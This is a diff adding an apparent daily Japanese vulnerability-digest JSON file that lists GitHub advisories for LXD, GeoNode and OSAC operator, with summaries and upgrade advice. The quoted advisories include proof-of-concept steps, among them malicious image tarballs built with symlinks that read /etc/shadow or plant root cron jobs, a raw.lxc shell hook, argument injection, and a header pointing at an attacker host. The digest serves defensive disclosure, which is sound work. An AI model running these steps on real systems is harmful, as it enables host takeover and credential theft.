@@ -1,0 +1,806 @@
+{
+  "version": 2,
+  "date": "2026-11-07",
+  "overview": "今日は10件の新規情報があり、CISA KEV に掲載された悪用確認済みのものはありません。最も注意すべきは Go パッケージ github.com/canonical/lxd の脆弱性 7件で、うち5件は CVSS 9.9（Critical）です。悪意あるイメージやシンボリックリンク、引数注入などにより、ホスト上での任意ファイル読み書きや root 権限でのコマンド実行につながります。残る2件はプロジェクト制限の回避（CVSS 7.7）です。ほかに、GeoNode の OS コマンドインジェクション（CVSS 8.8）と、OSAC operator の console-proxy におけるコード実行および SSRF（CVSS 不明、深刻度 high）があります。いずれも修正版が示されているため、該当する環境では更新を進めてください。",
+  "entries": [
+    {
+      "key": "GHSA-47w9-6r3f-938g",
+      "cves": [],
+      "sources": [
+        {
+          "id": "GHSA-47w9-6r3f-938g",
+          "source": "ghsa",
+          "title": "LXD has restricted project bypass leading to arbitrary command execution",
+          "description": "Reported from https://github.com/lxc/incus/security/advisories/GHSA-48q5-w887-33wv ### Summary Instance snapshots ignore the `restricted.containers.lowlevel=block` setting; allowing for arbitrary command execution on the Incus server by abusing lowlevel hooks such as `raw.lxc` and `raw.qemu`. ### Details Instance snapshots ignore the `restricted.containers.lowlevel=block` setting; allowing for arbitrary command execution on the Incus server by abusing lowlevel hooks such as `raw.lxc` and `raw.qemu`. As snapshots can be moved from one server to another, a malicious instance+snapshot can be crafted locally, moved to a restricted project and the snapshot restored for arbitrary command execution. In practice, this allows a malicious actor to execute arbitrary commands on the host with root privileges. ### PoC ``` # remote, restricted incus project set rem:project restricted.true incus project set rem:project restricted.containers.lowlevel=block # locally, unrestricted project incus init images:debian/trixie rce-raw-lxc incus config set rce-raw-lxc raw.lxc='lxc.hook.pre-start = /bin/sh -c \"/bin/id >/lxc-hook-prestart\"' incus snapshot create rce-raw-lxc snap0 #> allow transfer to restricted project incus config unset rce-raw-lxc raw.lxc # locally, transfer and trigger incus move rce-raw-lxc rem: --mode push incus snapshot restore rem:rce-raw-lxc snap0 incus start rem:rce-raw-lxc ``` ### Impact - Bypass of project restrictions. - Arbitrary command execution on the Incus server.",
+          "severity": "critical",
+          "cvss": 9.9,
+          "cves": [],
+          "products": [
+            "go:github.com/canonical/lxd"
+          ],
+          "published": "2026-11-06T19:51:26Z",
+          "url": "https://github.com/advisories/GHSA-47w9-6r3f-938g",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "go",
+                "name": "github.com/canonical/lxd",
+                "vulnerable": "< 0.0.0-20260630083100-c5184be310b1",
+                "patched": "0.0.0-20260630083100-c5184be310b1"
+              }
+            ],
+            "cwes": [
+              "CWE-862"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "LXD: スナップショット経由の制限回避と任意コマンド実行",
+        "summary_ja": "インスタンスのスナップショットが restricted.containers.lowlevel=block の設定を無視するため、raw.lxc や raw.qemu などの低レベルフックを悪用できます。細工したインスタンスとスナップショットを制限付きプロジェクトへ移して復元すると、ホスト上で root 権限の任意コマンドを実行される恐れがあります。",
+        "affected_ja": "Go パッケージ github.com/canonical/lxd の 0.0.0-20260630083100-c5184be310b1 より前のバージョン",
+        "action_ja": "0.0.0-20260630083100-c5184be310b1 以降へアップデートしてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "GHSA-pjff-c2wc-f6jm",
+      "cves": [],
+      "sources": [
+        {
+          "id": "GHSA-pjff-c2wc-f6jm",
+          "source": "ghsa",
+          "title": "LXD has arbitrary file write on client due to trusted image hash",
+          "description": "Reported from https://github.com/lxc/incus/security/advisories/GHSA-f6m5-xw2g-xc4x ### Summary An arbitrary file write exists in the Incus client when a malicious image server returns a crafted `Incus-Image-Hash` header. This can lead to arbitrary command execution as root on the server. ### Details - `cmd/incusd/images.go:611-684` handles `source.type=url` by HEADing the user-supplied URL, reading `Incus-Image-Hash` and `Incus-Image-URL`, and passing them to `imageDownload()` as `Alias` and `Server`. - `cmd/incusd/daemon_images.go:91-92` defaults `fp` to the caller-controlled alias string. - `cmd/incusd/daemon_images.go:333-335` builds `destName := filepath.Join(destDir, fp)`. - `cmd/incusd/daemon_images.go:469-523` enters the `direct` protocol branch, opens `destName` with `os.Create()`, and copies the HTTP response into that file. - `cmd/incusd/daemon_images.go:528-532` validates the SHA-256 only after the file has already been created and populated. - `cmd/incusd/daemon_images.go:337-344` cleanup only runs after the copy returns; a slow or held response extends the arbitrary-write window. A malicious image server returning something along the following will cause the arbitrary file write. ``` Incus-Image-Hash: ../../../../etc/cron.d/incus-direct-image-url-rce Incus-Image-URL: http://attacker/payload ``` ### PoC The script below creates a malicious image server and requests an Incus server to fetch the image. File write occurs when the image is unpacked. The following scri…",
+          "severity": "critical",
+          "cvss": 9.9,
+          "cves": [],
+          "products": [
+            "go:github.com/canonical/lxd"
+          ],
+          "published": "2026-11-06T19:36:55Z",
+          "url": "https://github.com/advisories/GHSA-pjff-c2wc-f6jm",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "go",
+                "name": "github.com/canonical/lxd",
+                "vulnerable": "< 0.0.0-20260630083100-c5184be310b1",
+                "patched": "0.0.0-20260630083100-c5184be310b1"
+              }
+            ],
+            "cwes": [
+              "CWE-20"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "LXD: 画像ハッシュ値の信頼による任意ファイル書き込み",
+        "summary_ja": "悪意ある画像サーバーが細工した Incus-Image-Hash ヘッダーを返すと、パストラバーサルにより任意の場所にファイルを書き込まれます。書き込み先に cron 関連ファイルなどを指定されると、サーバー上で root 権限のコマンド実行につながる可能性があります。",
+        "affected_ja": "Go パッケージ github.com/canonical/lxd の 0.0.0-20260630083100-c5184be310b1 より前のバージョン",
+        "action_ja": "0.0.0-20260630083100-c5184be310b1 以降へアップデートしてください。信頼できない URL からのイメージ取得は避けてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "GHSA-fmc8-p6q7-75cc",
+      "cves": [],
+      "sources": [
+        {
+          "id": "GHSA-fmc8-p6q7-75cc",
+          "source": "ghsa",
+          "title": "LXD has argument injection in backup compression algorithm leading to AFW and ACE",
+          "description": "Reported from https://github.com/lxc/incus/security/advisories/GHSA-v6mj-8pf4-hhw4 ### Summary Improper validation of user-provided backup compression algorithm leads to argument injection in the constructed command line. This leads to an arbitrary file write on the host, possibly leading to arbitrary command execution. ### Details Incus validates `compression_algorithm` by parsing it into fields and checking only the first token against an allowlist: ```go fields, err := shellquote.Split(value) ... if !slices.Contains([]string{\"bzip2\", \"gzip\", \"lz4\", \"lzma\", \"pigz\", \"pzstd\", \"pxz\", \"tar2sqfs\", \"xz\", \"zstd\"}, fields[0]) { return fmt.Errorf(\"Compression algorithm %q isn't currently supported\", fields[0]) } _, err = exec.LookPath(fields[0]) ``` Extra arguments are not rejected. `compressFile()` then prepends `-c` and passes the remaining user-supplied fields to the compressor: ```go args := []string{\"-c\"} if len(fields) > 1 { args = append(args, fields[1:]...) } cmd := exec.Command(fields[0], args...) cmd.Stdin = infile cmd.Stdout = outfile ``` With a value like: ```text zstd -d -f --pass-through -o /etc/cron.d/incus-zstd-rce -- /var/lib/incus/.../payload ``` the daemon executes the equivalent of: ```text zstd -c -d -f --pass-through -o /etc/cron.d/incus-zstd-rce -- /var/lib/incus/.../payload ``` ### PoC ``` python3 poc.py \\ --insecure --url https://remote-incus:8443 \\ --cert ~/.config/incus/client.crt --key ~/.config/incus/client.key \\ --instance c01 \\ --execute --yes-i-unders…",
+          "severity": "critical",
+          "cvss": 9.9,
+          "cves": [],
+          "products": [
+            "go:github.com/canonical/lxd"
+          ],
+          "published": "2026-11-06T19:36:37Z",
+          "url": "https://github.com/advisories/GHSA-fmc8-p6q7-75cc",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "go",
+                "name": "github.com/canonical/lxd",
+                "vulnerable": "< 0.0.0-20260630083100-c5184be310b1",
+                "patched": "0.0.0-20260630083100-c5184be310b1"
+              }
+            ],
+            "cwes": [
+              "CWE-20"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "LXD: バックアップ圧縮指定の引数注入で任意ファイル書き込み",
+        "summary_ja": "バックアップの圧縮アルゴリズム指定では先頭トークンしか検証されないため、追加の引数を注入できます。これによりホスト上の任意ファイルに書き込まれ、コマンド実行に至る可能性があります。",
+        "affected_ja": "Go パッケージ github.com/canonical/lxd の 0.0.0-20260630083100-c5184be310b1 より前のバージョン",
+        "action_ja": "0.0.0-20260630083100-c5184be310b1 以降へアップデートしてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "GHSA-vghh-5rfx-xhq8",
+      "cves": [],
+      "sources": [
+        {
+          "id": "GHSA-vghh-5rfx-xhq8",
+          "source": "ghsa",
+          "title": "LXD has arbitrary file read+write on host via rootfs/ symlink in malicious image",
+          "description": "Reported from https://github.com/lxc/incus/security/advisories/GHSA-2q3f-q5pq-g8wv ### Summary A specially crafted image can be used to read or create/write arbitrary files on the host; possibly leading to arbitrary command execution. ### Details Incus validates an image as soon as it sees a normal `metadata.yaml` and a `rootfs/` entry, but full extraction can later process a duplicate top-level `rootfs` symlink. Later, the stopped-container file API opens `d.RootfsPath()` and passes that file descriptor to `forkfile`, which chroots to it. ``` metadata.yaml rootfs/ rootfs -> / ``` In practice, this allows a malicious actor to access the host's filesystem with root privileges. ### PoC Below, we map the container's rootfs to `/` on the host, but it can be mapped anywhere. We then retrieve the host's `/etc/shadow` file and create a file in `/`. ``` #!/bin/sh set -eu tmpdir=$(mktemp -d) cleanup() { rm -rf \"${tmpdir}\" } trap cleanup EXIT INT QUIT TERM HUP mkdir -p \"${tmpdir}/img/rootfs\" cat \"${tmpdir}/img/metadata.yaml\" architecture: x86_64 creation_date: 1 properties: description: PoC rootfs symlink host afrw __EOF__ cd \"${tmpdir}/img\" tar --owner=0 --group=0 -f- -c * >../afrw-rootfs-symlink.tar # inject rootfs symlink rmdir rootfs ln -s / rootfs tar --owner=0 --group=0 -f ../afrw-rootfs-symlink.tar --append rootfs incus image import ../afrw-rootfs-symlink.tar --alias afrw-rootfs-symlink incus init afrw-rootfs-symlink afrw-rootfs-symlink # read incus file pull afrw-rootfs-symlink…",
+          "severity": "critical",
+          "cvss": 9.9,
+          "cves": [],
+          "products": [
+            "go:github.com/canonical/lxd"
+          ],
+          "published": "2026-11-06T19:36:07Z",
+          "url": "https://github.com/advisories/GHSA-vghh-5rfx-xhq8",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "go",
+                "name": "github.com/canonical/lxd",
+                "vulnerable": "< 0.0.0-20260630083100-c5184be310b1",
+                "patched": "0.0.0-20260630083100-c5184be310b1"
+              }
+            ],
+            "cwes": [
+              "CWE-73"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "LXD: 悪意ある画像の rootfs シンボリックリンクでホスト読み書き",
+        "summary_ja": "重複する rootfs シンボリックリンクを含む細工された画像により、ホスト上の任意ファイルを読み取り、または作成・書き込みできます。root 権限でホストのファイルシステムにアクセスされ、コマンド実行につながる可能性があります。",
+        "affected_ja": "Go パッケージ github.com/canonical/lxd の 0.0.0-20260630083100-c5184be310b1 より前のバージョン",
+        "action_ja": "0.0.0-20260630083100-c5184be310b1 以降へアップデートしてください。出所の不明な画像のインポートは避けてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "GHSA-jpf8-86f3-wp38",
+      "cves": [],
+      "sources": [
+        {
+          "id": "GHSA-jpf8-86f3-wp38",
+          "source": "ghsa",
+          "title": "LXD has arbitrary file read+write on host via templates/ symlink in malicious image",
+          "description": "Reported from https://github.com/lxc/incus/security/advisories/GHSA-vxp5-584q-c479 ### Summary A specially crafted image can be used to read or create/write arbitrary files on the host; possibly leading to arbitrary command execution. ### Details For container images, `internal/server/storage/utils.go` calls `archive.Unpack(imageFile, destPath, ...)`. The tar extraction path in `shared/archive/archive.go` excludes device nodes, but it does not reject a top-level `templates` symlink. In practice, this allows a malicious actor to access an arbitrary directory and edit arbitrary files in it. ### PoC Below, we map the templates directory to `/etc/cron.d` on the host, but it can be mapped anywhere. We then create a cronjob to run `id` as root. ``` #!/bin/sh set -eu tmpdir=$(mktemp -d) cleanup() { rm -rf \"${tmpdir}\" } trap cleanup EXIT INT QUIT TERM HUP mkdir -p \"${tmpdir}/img/rootfs\" ln -s /etc/cron.d \"${tmpdir}/img/templates\" cat \"${tmpdir}/img/metadata.yaml\" architecture: x86_64 creation_date: 1 properties: description: PoC templates symlink host afrw __EOF__ cd \"${tmpdir}/img\" tar --owner=0 --group=0 -f- -c * >../afrw-image-templates-symlink.tar incus image import ../afrw-image-templates-symlink.tar --alias afrw-image-templates-symlink incus init afrw-image-templates-symlink afrw-image-templates-symlink incus config template ls afrw-image-templates-symlink # read #incus config template show afrw-image-templates-symlink $FILENAME # write printf \"* * * * * root sh -c 'id>/pwned'\\…",
+          "severity": "critical",
+          "cvss": 9.9,
+          "cves": [],
+          "products": [
+            "go:github.com/canonical/lxd"
+          ],
+          "published": "2026-11-06T18:53:57Z",
+          "url": "https://github.com/advisories/GHSA-jpf8-86f3-wp38",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "go",
+                "name": "github.com/canonical/lxd",
+                "vulnerable": "< 0.0.0-20260203144152-d1c8ba15d160",
+                "patched": "0.0.0-20260203144152-d1c8ba15d160"
+              }
+            ],
+            "cwes": [
+              "CWE-73"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "LXD: 画像の templates シンボリックリンクでホスト読み書き",
+        "summary_ja": "画像展開時に最上位の templates シンボリックリンクが拒否されないため、細工した画像でホスト上の任意ディレクトリのファイルを編集できます。例として /etc/cron.d を指して root で実行される cron ジョブを作成できます。",
+        "affected_ja": "Go パッケージ github.com/canonical/lxd の 0.0.0-20260203144152-d1c8ba15d160 より前のバージョン",
+        "action_ja": "0.0.0-20260203144152-d1c8ba15d160 以降へアップデートしてください。出所の不明な画像のインポートは避けてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "GHSA-9j25-mm2h-2f76",
+      "cves": [],
+      "sources": [
+        {
+          "id": "GHSA-9j25-mm2h-2f76",
+          "source": "ghsa",
+          "title": "LXD has arbitrary file write on host via `exec-output` symlink in crafted image",
+          "description": "Reported from https://github.com/lxc/incus/security/advisories/GHSA-48q5-w887-33wv ### Summary The `record-output` parameter of the `/instances/$name/exec` endpoint stores the output of the command in the `exec-output` directory of the instance. If `exec-output` is a symlink, file named `exec_UUID.stdout` and `exec_UUID.stderr` can be written to an arbitrary location where the `.stdout` file will contain arbitrary content. This behavior can be abused for arbitrary command execution. ### Details When an image is unpacked, top-level symlinks are extracted as is; allowing for `exec-output` to be placed on disk. In `instance_exec.go`, `os.Mkdir` continues of `exec-output` exists and `os.OpenFile` follows the `exec-output` symlink. ### PoC Below, we place the `exec_UUID.stdout` file in `/etc/cron.d` on the host for arbitrary command execution. ``` #!/bin/sh # usage: $0 existing-imagefp set -eu basefp=\"${1}\" die() { printf '%s' \"${@}\" >&2 exit 1 } command -v curl >/dev/null 2>&1 || die 'error: curl not found\\n' command -v python3 >/dev/null 2>&1 || die 'error: python3 not found\\n' tmpdir=$(mktemp -d) cleanup() { rm -rf \"${tmpdir}\" } trap cleanup EXIT INT QUIT TERM HUP # insert exec-output symlink incus image export \"${basefp}\" \"${tmpdir}/img\" mkdir \"${tmpdir}/repack\" cd \"${tmpdir}/repack\" xz -cd \"${tmpdir}/img\" | tar -f- -vx rm -rf exec-output ln -s /etc/cron.d exec-output tar -f- -c * | gzip -c9 >\"${tmpdir}/img\" cd - >/dev/null incus image import \"${tmpdir}\"/img* --alias afw-exec-…",
+          "severity": "critical",
+          "cvss": 9.9,
+          "cves": [],
+          "products": [
+            "go:github.com/canonical/lxd"
+          ],
+          "published": "2026-11-06T18:45:51Z",
+          "url": "https://github.com/advisories/GHSA-9j25-mm2h-2f76",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "go",
+                "name": "github.com/canonical/lxd",
+                "vulnerable": "< 0.0.0-20260626085134-124f90100640",
+                "patched": "0.0.0-20260626085134-124f90100640"
+              }
+            ],
+            "cwes": [
+              "CWE-73"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "LXD: exec-output シンボリックリンクで任意ファイル書き込み",
+        "summary_ja": "画像に exec-output のシンボリックリンクを仕込むと、exec の record-output で出力ファイルを任意の場所に書き込めます。.stdout ファイルの内容は任意にでき、cron などを経由してコマンド実行に悪用されます。",
+        "affected_ja": "Go パッケージ github.com/canonical/lxd の 0.0.0-20260626085134-124f90100640 より前のバージョン",
+        "action_ja": "0.0.0-20260626085134-124f90100640 以降へアップデートしてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-33050",
+      "cves": [
+        "CVE-2026-33050"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-9fpx-fr6j-2vh6",
+          "source": "ghsa",
+          "title": "GeoNode has OS command injection via uploaded file layer name",
+          "description": "Arbitrary OS commands can be executed on the GeoNode by uploading a vector file with a crafted layer name.",
+          "severity": "high",
+          "cvss": 8.8,
+          "cves": [
+            "CVE-2026-33050"
+          ],
+          "products": [
+            "pip:GeoNode"
+          ],
+          "published": "2026-11-06T19:39:38Z",
+          "url": "https://github.com/advisories/GHSA-9fpx-fr6j-2vh6",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "pip",
+                "name": "GeoNode",
+                "vulnerable": "< 5.1.0",
+                "patched": "5.1.0"
+              }
+            ],
+            "cwes": [
+              "CWE-78"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "GeoNode: レイヤー名経由の OS コマンドインジェクション",
+        "summary_ja": "細工したレイヤー名を持つベクターファイルをアップロードすると、GeoNode 上で任意の OS コマンドを実行できます。",
+        "affected_ja": "pip パッケージ GeoNode 5.1.0 より前のバージョン",
+        "action_ja": "GeoNode 5.1.0 以降へアップデートしてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "GHSA-7mr3-28h5-m5vx",
+      "cves": [],
+      "sources": [
+        {
+          "id": "GHSA-7mr3-28h5-m5vx",
+          "source": "ghsa",
+          "title": "LXD has project restriction bypass for custom volume copy across projects ",
+          "description": "Reported from https://github.com/lxc/incus/security/advisories/GHSA-64f3-v33m-w89f ### Summary Missing authorization checks exist for custom volume copying where an attacker knowing the name of a project that they don't have access to and the name of a custom volume in that project can copy the custom volume to a new project. This issue could allow an attacker to access secrets in custom volumes they are not authorized to access. ### Details The storage volume creation handler authorizes creation in the target project, then passes `req.Source.Project` into the custom-volume copy path without checking that the caller can view the source volume. `req.Source.Project` is the attacker-controlled field. It is resolved to a storage volume project name and passed directly to `CreateCustomVolumeFromCopy`. No `allowPermission` or entitlement check (e.g. `CanView` on the source volume) is performed. From my understanding, the copy must occur on the same server. However, once the copy has been done, nothing prevents a malicious actor from moving the volume to another server. ### PoC #### Setup We assume the target server is remotely accessible and a user/certificate has been added. ``` # create a new project and instance incus project create secrets incus profile show default | incus --project secrets edit default incus --project secrets storage volume create default secret-vol # restrict an existing certificate to prevent access to the project incus config trust edit cert-fp #> set, for…",
+          "severity": "high",
+          "cvss": 7.7,
+          "cves": [],
+          "products": [
+            "go:github.com/canonical/lxd"
+          ],
+          "published": "2026-11-06T19:51:16Z",
+          "url": "https://github.com/advisories/GHSA-7mr3-28h5-m5vx",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "go",
+                "name": "github.com/canonical/lxd",
+                "vulnerable": "< 0.0.0-20260630083100-c5184be310b1",
+                "patched": "0.0.0-20260630083100-c5184be310b1"
+              }
+            ],
+            "cwes": [
+              "CWE-284"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "LXD: カスタムボリュームのコピーでプロジェクト制限を回避",
+        "summary_ja": "コピー元ボリュームの閲覧権限が検査されないため、アクセス権のないプロジェクトのカスタムボリューム名を知る攻撃者がそれを別プロジェクトへコピーできます。ボリューム内の機密情報が読み取られる恐れがあります。",
+        "affected_ja": "Go パッケージ github.com/canonical/lxd の 0.0.0-20260630083100-c5184be310b1 より前のバージョン",
+        "action_ja": "0.0.0-20260630083100-c5184be310b1 以降へアップデートしてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "GHSA-qx75-2p3r-pwm5",
+      "cves": [],
+      "sources": [
+        {
+          "id": "GHSA-qx75-2p3r-pwm5",
+          "source": "ghsa",
+          "title": "LXD has project restriction bypass in instance copy across projects ",
+          "description": "Reported from https://github.com/lxc/incus/security/advisories/GHSA-c9f5-j9c3-mhrg ### Summary Missing authorization checks exist for instance copying where an attacker knowing the name of a project that they don't have access to and the name of an instance in that project can copy the instance to a new project. This issue could allow an attacker to access secrets in instances they are not authorized to access. ### Details `cmd/incusd/instances.go` authorizes `POST /1.0/instances` against the target project. In the copy path, `cmd/incusd/instances_post.go` then loads the source instance from `req.Source.Project` without checking whether the caller can view that source instance. From my understanding, the copy must occur on the same server. However, once the copy has been done, nothing prevents a malicious actor from moving the instance to another server. ### PoC #### Setup We assume the target server is remotely accessible and a user/certificate has been added. ``` # create a new project and instance incus project create secrets incus profile show default | incus --project secrets edit default incus --project secrets init images:debian/trixie secret # restrict an existing certificate to prevent access to the project incus config trust edit cert-fp #> set, for example restricted: true projects: - default # verification, with the restricted certificate incus ls remote: ``` #### Exploitation The below script was partly generated. To copy the `secret` instance to the `default` pr…",
+          "severity": "high",
+          "cvss": 7.7,
+          "cves": [],
+          "products": [
+            "go:github.com/canonical/lxd"
+          ],
+          "published": "2026-11-06T19:51:00Z",
+          "url": "https://github.com/advisories/GHSA-qx75-2p3r-pwm5",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "go",
+                "name": "github.com/canonical/lxd",
+                "vulnerable": "< 0.0.0-20260630083100-c5184be310b1",
+                "patched": "0.0.0-20260630083100-c5184be310b1"
+              }
+            ],
+            "cwes": [
+              "CWE-284"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "LXD: インスタンスのコピーでプロジェクト制限を回避",
+        "summary_ja": "コピー元インスタンスの閲覧権限が検査されないため、アクセス権のないプロジェクトのインスタンス名を知る攻撃者がそれを別プロジェクトへコピーできます。インスタンス内の機密情報が読み取られる恐れがあります。",
+        "affected_ja": "Go パッケージ github.com/canonical/lxd の 0.0.0-20260630083100-c5184be310b1 より前のバージョン",
+        "action_ja": "0.0.0-20260630083100-c5184be310b1 以降へアップデートしてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-62284",
+      "cves": [
+        "CVE-2026-62284"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-5w5g-j6hw-6p8f",
+          "source": "ghsa",
+          "title": "OSAC operator: Kubeconfig credential-plugin execution and SSRF in console proxy",
+          "description": "### Impact The console-proxy's RemoteConfigResolver parses kubeconfig data from Kubernetes Secrets using clientcmd.RESTConfigFromKubeConfig without sanitizing the resulting rest.Config. A kubeconfig containing an exec plugin stanza (under users[].user.exec) is faithfully preserved. When rest.TransportFor later builds the HTTP transport for the upstream WebSocket connection, client-go invokes the exec plugin — spawning an arbitrary process as the osac-console-proxy service account. This allows remote code execution inside the console-proxy pod for any principal that can create or modify a Secret with the label osac.openshift.io/remote-cluster-kubeconfig: \"true\" in a namespace where the console-proxy has Secret read access (governed by its RoleBinding). A secondary vector exists via attacker-controlled clusters[].server, enabling server-side request forgery (SSRF) from within the proxy pod. Affected configurations: any deployment using remote or auto VM cluster mode (the default). Deployments using local mode exclusively are not affected, as they do not read kubeconfig Secrets. ### Patches The fix is two lines in internal/consoleproxy/config_resolver.go, applied immediately after clientcmd.RESTConfigFromKubeConfig returns: config.ExecProvider = nil config.AuthProvider = nil This is patched in `0.0.4`. Users should upgrade to the first release containing this patch once available. ### Workarounds - Restrict Secret creation in the namespace where the osac-console-proxy-secret-rea…",
+          "severity": "high",
+          "cvss": null,
+          "cves": [
+            "CVE-2026-62284"
+          ],
+          "products": [
+            "go:github.com/osac-project/osac-operator"
+          ],
+          "published": "2026-11-06T18:12:40Z",
+          "url": "https://github.com/advisories/GHSA-5w5g-j6hw-6p8f",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "go",
+                "name": "github.com/osac-project/osac-operator",
+                "vulnerable": "< 0.0.4",
+                "patched": "0.0.4"
+              }
+            ],
+            "cwes": [
+              "CWE-94"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "OSAC operator: console-proxy の任意コード実行と SSRF",
+        "summary_ja": "console-proxy が Secret の kubeconfig を無害化せずに使うため、exec プラグインが指定されていると任意のプロセスが実行されます。対象ラベル付き Secret を作成・変更できる主体が、proxy の Pod 内でコードを実行できます。clusters[].server を悪用した SSRF も可能です。",
+        "affected_ja": "Go パッケージ github.com/osac-project/osac-operator の 0.0.4 より前のバージョン。remote または auto モード（既定）が対象で、local モードのみの構成は影響を受けません。CVSS は不明です（深刻度は high）。",
+        "action_ja": "0.0.4 以降へアップデートしてください。アドバイザリには「修正を含む最初のリリースが公開されたら更新する」とあるため、提供状況を確認してください。回避策として、対象ラベル付き Secret を作成できる権限を制限してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    }
+  ],
+  "followups": [],
+  "overflow_entries": [],
+  "errors": [],
+  "rebuilt": true,
+  "items": [
+    {
+      "id": "GHSA-47w9-6r3f-938g",
+      "source": "ghsa",
+      "title": "LXD has restricted project bypass leading to arbitrary command execution",
+      "description": "Reported from https://github.com/lxc/incus/security/advisories/GHSA-48q5-w887-33wv ### Summary Instance snapshots ignore the `restricted.containers.lowlevel=block` setting; allowing for arbitrary command execution on the Incus server by abusing lowlevel hooks such as `raw.lxc` and `raw.qemu`. ### Details Instance snapshots ignore the `restricted.containers.lowlevel=block` setting; allowing for arbitrary command execution on the Incus server by abusing lowlevel hooks such as `raw.lxc` and `raw.qemu`. As snapshots can be moved from one server to another, a malicious instance+snapshot can be crafted locally, moved to a restricted project and the snapshot restored for arbitrary command execution. In practice, this allows a malicious actor to execute arbitrary commands on the host with root privileges. ### PoC ``` # remote, restricted incus project set rem:project restricted.true incus project set rem:project restricted.containers.lowlevel=block # locally, unrestricted project incus init images:debian/trixie rce-raw-lxc incus config set rce-raw-lxc raw.lxc='lxc.hook.pre-start = /bin/sh -c \"/bin/id >/lxc-hook-prestart\"' incus snapshot create rce-raw-lxc snap0 #> allow transfer to restricted project incus config unset rce-raw-lxc raw.lxc # locally, transfer and trigger incus move rce-raw-lxc rem: --mode push incus snapshot restore rem:rce-raw-lxc snap0 incus start rem:rce-raw-lxc ``` ### Impact - Bypass of project restrictions. - Arbitrary command execution on the Incus server.",
+      "severity": "critical",
+      "cvss": 9.9,
+      "cves": [],
+      "products": [
+        "go:github.com/canonical/lxd"
+      ],
+      "published": "2026-11-06T19:51:26Z",
+      "url": "https://github.com/advisories/GHSA-47w9-6r3f-938g",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "go",
+            "name": "github.com/canonical/lxd",
+            "vulnerable": "< 0.0.0-20260630083100-c5184be310b1",
+            "patched": "0.0.0-20260630083100-c5184be310b1"
+          }
+        ],
+        "cwes": [
+          "CWE-862"
+        ]
+      },
+      "summary": {
+        "title_ja": "LXD: スナップショット経由の制限回避と任意コマンド実行",
+        "summary_ja": "インスタンスのスナップショットが restricted.containers.lowlevel=block の設定を無視するため、raw.lxc や raw.qemu などの低レベルフックを悪用できます。細工したインスタンスとスナップショットを制限付きプロジェクトへ移して復元すると、ホスト上で root 権限の任意コマンドを実行される恐れがあります。",
+        "affected_ja": "Go パッケージ github.com/canonical/lxd の 0.0.0-20260630083100-c5184be310b1 より前のバージョン",
+        "action_ja": "0.0.0-20260630083100-c5184be310b1 以降へアップデートしてください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "GHSA-47w9-6r3f-938g"
+    },
+    {
+      "id": "GHSA-pjff-c2wc-f6jm",
+      "source": "ghsa",
+      "title": "LXD has arbitrary file write on client due to trusted image hash",
+      "description": "Reported from https://github.com/lxc/incus/security/advisories/GHSA-f6m5-xw2g-xc4x ### Summary An arbitrary file write exists in the Incus client when a malicious image server returns a crafted `Incus-Image-Hash` header. This can lead to arbitrary command execution as root on the server. ### Details - `cmd/incusd/images.go:611-684` handles `source.type=url` by HEADing the user-supplied URL, reading `Incus-Image-Hash` and `Incus-Image-URL`, and passing them to `imageDownload()` as `Alias` and `Server`. - `cmd/incusd/daemon_images.go:91-92` defaults `fp` to the caller-controlled alias string. - `cmd/incusd/daemon_images.go:333-335` builds `destName := filepath.Join(destDir, fp)`. - `cmd/incusd/daemon_images.go:469-523` enters the `direct` protocol branch, opens `destName` with `os.Create()`, and copies the HTTP response into that file. - `cmd/incusd/daemon_images.go:528-532` validates the SHA-256 only after the file has already been created and populated. - `cmd/incusd/daemon_images.go:337-344` cleanup only runs after the copy returns; a slow or held response extends the arbitrary-write window. A malicious image server returning something along the following will cause the arbitrary file write. ``` Incus-Image-Hash: ../../../../etc/cron.d/incus-direct-image-url-rce Incus-Image-URL: http://attacker/payload ``` ### PoC The script below creates a malicious image server and requests an Incus server to fetch the image. File write occurs when the image is unpacked. The following scri…",
+      "severity": "critical",
+      "cvss": 9.9,
+      "cves": [],
+      "products": [
+        "go:github.com/canonical/lxd"
+      ],
+      "published": "2026-11-06T19:36:55Z",
+      "url": "https://github.com/advisories/GHSA-pjff-c2wc-f6jm",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "go",
+            "name": "github.com/canonical/lxd",
